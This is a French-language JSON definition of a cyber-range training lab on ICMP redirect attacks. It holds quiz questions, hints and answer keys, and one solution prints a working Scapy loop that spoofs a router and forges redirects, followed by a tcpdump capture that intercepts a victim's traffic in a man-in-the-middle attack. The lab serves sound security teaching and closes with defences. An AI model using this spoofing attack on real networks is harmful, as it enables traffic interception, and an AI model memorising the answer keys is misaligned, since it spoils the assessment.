@@ -1,0 +1,263 @@
+{
+  "title": "SEED Lab - ICMP Redirect Attack",
+  "description": "Adaptation CyberRangeCZ du SEED Lab « ICMP Redirect Attack » : forger des messages ICMP redirect pour détourner le routage d'une victime vers un routeur malveillant, monter une attaque man-in-the-middle, et capturer un secret propre à chaque étudiant qui ne transite par le routeur malveillant qu'après une redirection réussie. Une VM, six conteneurs sur deux réseaux, Scapy côté attaquant.",
+  "prerequisites": [
+    "Bases de la ligne de commande Linux",
+    "Notions de routage IP (table de routage, passerelle)",
+    "Notions d'ICMP et de capture de paquets"
+  ],
+  "outcomes": [
+    "Expliquer le rôle des messages ICMP redirect et pourquoi ils sont dangereux.",
+    "Forger une redirection ICMP avec Scapy et vérifier son effet (cache de routage).",
+    "Comprendre les limites de l'attaque (passerelle locale, machine inexistante).",
+    "Monter un MITM sur le trafic détourné et capturer/modifier des paquets.",
+    "Comprendre le rôle de send_redirects et du sens de capture.",
+    "Connaître les défenses contre l'attaque ICMP redirect."
+  ],
+  "state": "UNRELEASED",
+  "show_stepper_bar": true,
+  "estimated_duration": 83,
+  "variant_sandboxes": true,
+  "levels": [
+    {
+      "title": "Introduction",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 5,
+      "minimal_possible_solve_time": null,
+      "content": "# SEED Lab — ICMP Redirect Attack\n\nUn **ICMP redirect** est un message qu'un routeur envoie à un hôte pour lui dire « pour cette destination, passe plutôt par cet autre routeur ». Il n'y a aucune authentification : un attaquant peut en forger pour **détourner le routage** d'une victime et devenir *man-in-the-middle*.\n\nSix machines (conteneurs Docker), deux réseaux reliés par un routeur légitime :\n\n| Réseau | Machines |\n|-|-|\n| `10.9.0.0/24` | victime `…5`, attaquant `…105`, **routeur malveillant** `…111`, Routeur `…11` |\n| `192.168.60.0/24` | HostB1 `…5`, HostB2 `…6`, Routeur `…11` |\n\nLa victime joint `192.168.60.0/24` via le routeur **légitime** `10.9.0.11`. Votre objectif : par une redirection ICMP usurpant ce routeur, faire passer le trafic de la victime vers `192.168.60.5` par le **routeur malveillant** `10.9.0.111`.\n\n**Notions :** IP et ICMP, attaque ICMP redirect, routage."
+    },
+    {
+      "title": "Accès à la sandbox",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 3,
+      "minimal_possible_solve_time": null,
+      "passkey": "start",
+      "cloud_content": "Soumettez **`start`** une fois connecté.\n\nVous êtes sur la VM. Les machines sont des conteneurs. Ouvrez un shell sur le routeur malveillant (d'où vous mènerez la capture) ou l'attaquant :\n```\ndocker ps\ndocker exec -it malicious-router-10.9.0.111 bash\n```\nÉcrivez vos scripts dans `/volumes`. Consultez le guide : `cat ~/lab/README.txt`.\n\nSur la victime, l'état de départ : `docker exec -it victim-10.9.0.5 ip route` (destination via 10.9.0.11).",
+      "local_content": "Ce scénario n'a pas été testé en sandbox locale. Utilisez la sandbox cloud."
+    },
+    {
+      "title": "Tâche 1 : lancer la redirection ICMP (QCM)",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 12,
+      "minimal_possible_solve_time": null,
+      "answer": "C",
+      "answer_variable_name": null,
+      "content": "Vous forgez un paquet **ICMP redirect** (type 5, code 1) usurpant le routeur légitime (`src=10.9.0.11`) vers la victime, avec `gw=10.9.0.111`, pour la destination `192.168.60.5`. Après une attaque réussie, comment le vérifiez-vous sur la victime et qu'y voit-on ?\n\nSoumettez la **lettre** :\n- **A.** `ip route` montre une route modifiée vers 192.168.60.5.\n- **B.** Rien n'est observable : une redirection ne change aucun état.\n- **C.** `ip route show cache` montre « 192.168.60.5 via 10.9.0.111 » : la redirection affecte le **cache** de routage (pas la table), jusqu'à expiration de l'entrée.\n- **D.** `arp -n` montre la MAC de 10.9.0.111 pour 192.168.60.5.",
+      "solution": "Une redirection ICMP ne modifie pas la **table** de routage mais le **cache** : `ip route show cache` sur la victime affiche « 192.168.60.5 via 10.9.0.111 … cache <redirected> ». Important : le noyau n'accepte la redirection que si la victime a **récemment envoyé** un paquet vers 192.168.60.5 (contrôle de cohérence sur le paquet encapsulé). Ici un bot émet ce trafic en continu, ce qui fiabilise l'attaque. Bonne réponse : **C**.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Table ou cache ?",
+          "content": "Une redirection ICMP n'altère pas la table de routage : elle crée une entrée dans le CACHE de routage, temporaire. Regardez `ip route show cache`.",
+          "hint_penalty": 7,
+          "order": 0
+        },
+        {
+          "title": "Le contrôle de cohérence",
+          "content": "Le noyau vérifie que la redirection correspond à un paquet que la victime vient d'émettre (champ ip2 encapsulé). Le bot de la victime fournit ce trafic en continu.",
+          "hint_penalty": 7,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 3,
+      "attachments": [],
+      "max_score": 20,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Question 1 : rediriger vers une machine distante ? (QCM)",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 8,
+      "minimal_possible_solve_time": null,
+      "answer": "B",
+      "answer_variable_name": null,
+      "content": "Peut-on utiliser une redirection ICMP pour détourner la victime vers une passerelle qui **n'est pas sur son réseau local** (`icmp.gw` = une machine distante) ?\n\nSoumettez la **lettre** :\n- **A.** Oui, n'importe quelle IP peut servir de passerelle.\n- **B.** Non : le noyau de la victime **ignore** une redirection dont la nouvelle passerelle n'est pas sur le réseau local (une passerelle doit être directement joignable, « on-link »).\n- **C.** Oui, mais seulement si la machine distante répond au ping.\n- **D.** Oui, après un redémarrage de la victime.",
+      "solution": "Une passerelle doit être sur le même lien que la victime. Une redirection pointant vers une IP hors du LAN est rejetée : le cache ne change pas. Bonne réponse : **B**.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Qu'est-ce qu'une passerelle valide ?",
+          "content": "Le prochain saut doit être directement joignable sur le réseau local. Essayez une `gw` hors du LAN et regardez `ip route show cache` (rien ne change).",
+          "hint_penalty": 7,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 3,
+      "attachments": [],
+      "max_score": 20,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Question 2 : rediriger vers une machine locale inexistante ? (QCM)",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 8,
+      "minimal_possible_solve_time": null,
+      "answer": "D",
+      "answer_variable_name": null,
+      "content": "Et si `icmp.gw` est une adresse **locale mais inexistante / hors ligne** (sur le LAN de la victime) ?\n\nSoumettez la **lettre** :\n- **A.** Le noyau ignore la redirection (il vérifie que la passerelle existe).\n- **B.** La connexion continue normalement via le routeur légitime.\n- **C.** La redirection renvoie une erreur ICMP à l'attaquant.\n- **D.** La redirection est **acceptée** (la passerelle est « locale »), le cache est mis à jour, mais le trafic vers 192.168.60.5 est **perdu** : personne ne répond à l'ARP de cette fausse passerelle, la victime ne joint plus la destination.",
+      "solution": "Le noyau ne vérifie que le caractère local de la passerelle, pas son existence. Il accepte donc la redirection et met le cache à jour, mais comme aucune machine ne porte cette IP, l'ARP échoue et les paquets sont perdus (déni de service de fait). Bonne réponse : **D**.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Accepté puis… ?",
+          "content": "La redirection est acceptée (passerelle « locale »). Mais pour envoyer à cette passerelle, la victime doit résoudre son adresse MAC par ARP. Que se passe-t-il si personne ne répond ?",
+          "hint_penalty": 7,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 3,
+      "attachments": [],
+      "max_score": 20,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Question 3 : les sysctls send_redirects du routeur malveillant (QCM)",
+      "level_type": "TRAINING_LEVEL",
+      "order": 5,
+      "estimated_duration": 8,
+      "minimal_possible_solve_time": null,
+      "answer": "A",
+      "answer_variable_name": null,
+      "content": "Le routeur malveillant est configuré avec `net.ipv4.conf.all.send_redirects=0` (et `default`/`eth0`). À quoi servent ces réglages, et que se passe-t-il si vous les mettez à **1** puis relancez l'attaque ?\n\nSoumettez la **lettre** :\n- **A.** Ils empêchent le routeur malveillant d'**émettre lui-même** des ICMP redirect. En relayant le trafic de la victime sur le **même** LAN vers le vrai routeur, Linux enverrait sinon une redirection à la victime (« passe directement par 10.9.0.11 »), ce qui **annulerait** l'attaque. À 1 : l'attaque est défaite, la victime revient au routeur légitime.\n- **B.** Ils activent le routage IP sur le routeur malveillant.\n- **C.** Ils empêchent la capture de paquets.\n- **D.** Ils n'ont aucun effet observable.",
+      "solution": "Quand un routeur reçoit un paquet et le réexpédie **par la même interface** d'où il vient, Linux prévient l'émetteur par un ICMP redirect « va directement par le bon routeur ». Pour notre routeur malveillant, cela révélerait et annulerait l'attaque : on désactive donc `send_redirects`. À 1, la victime reçoit cette redirection « honnête » et cesse de passer par nous. Bonne réponse : **A**.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Qui envoie des redirects ?",
+          "content": "Un routeur qui réexpédie un paquet sur l'interface d'arrivée envoie, par défaut, un ICMP redirect à l'émetteur. Réfléchissez à ce que cela ferait à NOTRE attaque.",
+          "hint_penalty": 7,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 3,
+      "attachments": [],
+      "max_score": 20,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Tâche 2 : MITM — capturer le secret victime → 192.168.60.5",
+      "level_type": "TRAINING_LEVEL",
+      "order": 6,
+      "estimated_duration": 20,
+      "minimal_possible_solve_time": null,
+      "answer": null,
+      "answer_variable_name": "flag_capture",
+      "content": "Un bot sur la **victime** (10.9.0.5) envoie en continu un secret à **192.168.60.5** sur le port TCP **7070**. Par défaut, ce trafic part par le routeur **légitime** 10.9.0.11 : le routeur malveillant ne le voit pas.\n\n**Objectif noté.**\n1. Depuis l'attaquant **ou** le routeur malveillant, lancez l'attaque **ICMP redirect** (en boucle) pour que la victime route 192.168.60.5 via **10.9.0.111**.\n2. Gardez le routage activé sur le routeur malveillant (`sysctl net.ipv4.ip_forward=1`) pour que la connexion aboutisse.\n3. Sur le **routeur malveillant**, capturez le trafic détourné et lisez le secret.\n\nLe secret a la forme `icmp-mitm-secret:XXXXXXXX`. **Soumettez la partie `XXXXXXXX`.** Chaque étudiant a son propre secret.",
+      "solution": "Sur le routeur malveillant (`docker exec -it malicious-router-10.9.0.111 bash`) :\n```\nsysctl -w net.ipv4.ip_forward=1\n# redirection ICMP en boucle (usurpe le routeur legitime 10.9.0.11)\npython3 - <<'PY' &\nfrom scapy.all import IP, ICMP, UDP, send\nimport time\npkt = IP(src=\"10.9.0.11\", dst=\"10.9.0.5\")/ICMP(type=5, code=1, gw=\"10.9.0.111\")/IP(src=\"10.9.0.5\", dst=\"192.168.60.5\")/UDP()\nwhile True:\n    send(pkt, verbose=0); time.sleep(1)\nPY\n# capture du trafic detourne\ntcpdump -i eth0 -nA 'tcp port 7070 and src host 10.9.0.5'\n```\nVous verrez `icmp-mitm-secret:XXXXXXXX` : soumettez `XXXXXXXX`. *(Vérifiez au besoin `ip route show cache` sur la victime.)*",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Forger la redirection",
+          "content": "Scapy : `IP(src=routeur_legitime, dst=victime)/ICMP(type=5, code=1, gw=routeur_malveillant)/IP(src=victime, dst=192.168.60.5)/UDP()`. Envoyez en boucle.",
+          "hint_penalty": 15,
+          "order": 0
+        },
+        {
+          "title": "Laisser passer la connexion",
+          "content": "Gardez `sysctl net.ipv4.ip_forward=1` sur le routeur malveillant : sinon la connexion victime→destination n'aboutit pas et aucune donnée ne circule.",
+          "hint_penalty": 20,
+          "order": 1
+        },
+        {
+          "title": "Capturer au bon endroit",
+          "content": "Le trafic détourné arrive sur le routeur malveillant : `tcpdump -i eth0 -nA 'tcp port 7070 and src host 10.9.0.5'`.",
+          "hint_penalty": 20,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 20,
+      "attachments": [],
+      "max_score": 80,
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Question 4 : quelle direction capturer ? (QCM)",
+      "level_type": "TRAINING_LEVEL",
+      "order": 7,
+      "estimated_duration": 8,
+      "minimal_possible_solve_time": null,
+      "answer": "C",
+      "answer_variable_name": null,
+      "content": "Dans votre MITM, vous n'avez besoin d'intercepter le trafic que dans **une seule** direction. Laquelle, et pourquoi ?\n\nSoumettez la **lettre** :\n- **A.** 192.168.60.5 → victime, car c'est la réponse de la destination.\n- **B.** Les deux directions, sinon la connexion se casse.\n- **C.** **victime → 192.168.60.5**, car **seule cette direction est redirigée** par l'attaque ICMP ; le chemin retour n'est pas affecté et ne passe pas par le routeur malveillant.\n- **D.** Aucune : la direction n'a pas d'importance.",
+      "solution": "La redirection ne concerne que la route de la victime **vers** 192.168.60.5 : seul ce sens transite par le routeur malveillant. Le retour (destination → victime) emprunte le routeur légitime et n'est pas interceptable ici. Bonne réponse : **C**.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Qu'a-t-on détourné ?",
+          "content": "L'attaque change seulement la route de la victime vers la destination. Le trafic retour n'est pas redirigé.",
+          "hint_penalty": 7,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 3,
+      "attachments": [],
+      "max_score": 20,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Question 5 : filtrer par IP ou par MAC ? (QCM)",
+      "level_type": "TRAINING_LEVEL",
+      "order": 8,
+      "estimated_duration": 8,
+      "minimal_possible_solve_time": null,
+      "answer": "B",
+      "answer_variable_name": null,
+      "content": "Dans le programme *sniff-and-spoof* sur le routeur malveillant, pour capturer le trafic de la victime (10.9.0.5), vaut-il mieux filtrer sur son **adresse IP** ou sur son **adresse MAC** ? (Essayez les deux.)\n\nSoumettez la **lettre** :\n- **A.** L'IP source : c'est équivalent et plus simple.\n- **B.** **La MAC de la victime.** Si vous filtrez sur l'IP source (10.9.0.5), vous capturez aussi les paquets que **votre propre programme réémet** — ils conservent l'IP source de la victime — d'où une **boucle**. Les paquets réémis partent avec la MAC du routeur malveillant : filtrer sur la MAC de la victime les exclut.\n- **C.** Peu importe : les deux sont strictement équivalents.\n- **D.** Ni l'un ni l'autre : filtrez uniquement par numéro de port.",
+      "solution": "Votre sniff-and-spoof réémet les paquets modifiés en conservant l'IP source de la victime, mais avec la MAC du routeur malveillant. Un filtre par **IP** source re-capture donc vos propres réémissions (boucle) ; un filtre par **MAC** source de la victime ne capture que les vrais paquets de la victime. Bonne réponse : **B**.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Que deviennent vos réémissions ?",
+          "content": "`send()` réémet avec l'IP source d'origine (celle de la victime) mais la MAC de l'émetteur (le routeur malveillant). Lequel des deux filtres évite de re-capturer vos propres paquets ?",
+          "hint_penalty": 7,
+          "order": 0
+        }
+      ],
+      "incorrect_answer_limit": 3,
+      "attachments": [],
+      "max_score": 20,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Fin",
+      "level_type": "INFO_LEVEL",
+      "order": 9,
+      "estimated_duration": 3,
+      "minimal_possible_solve_time": null,
+      "content": "Bravo. Vous avez détourné le routage d'une victime par une redirection ICMP forgée, relayé son trafic par un routeur malveillant, et **capturé un secret** qui ne circulait qu'entre la victime et un autre réseau.\n\n**À retenir.** ICMP redirect n'authentifie rien ; la nouvelle passerelle doit être **locale** (Q1) ; si elle est locale mais inexistante, le trafic est perdu (Q2). Un vrai routeur trahirait l'attaque en émettant ses propres redirects, d'où `send_redirects=0` (Q3). Seul le sens **victime → destination** est détourné (Q4), et il faut filtrer par **MAC** pour ne pas boucler sur ses propres paquets (Q5). **Défenses :** ignorer les redirections ICMP (`accept_redirects=0`), segmenter le réseau, authentifier/chiffrer le routage.\n\nScore total : 200 points = 20/20 (note = points ÷ 10)."
+    }
+  ]
+}
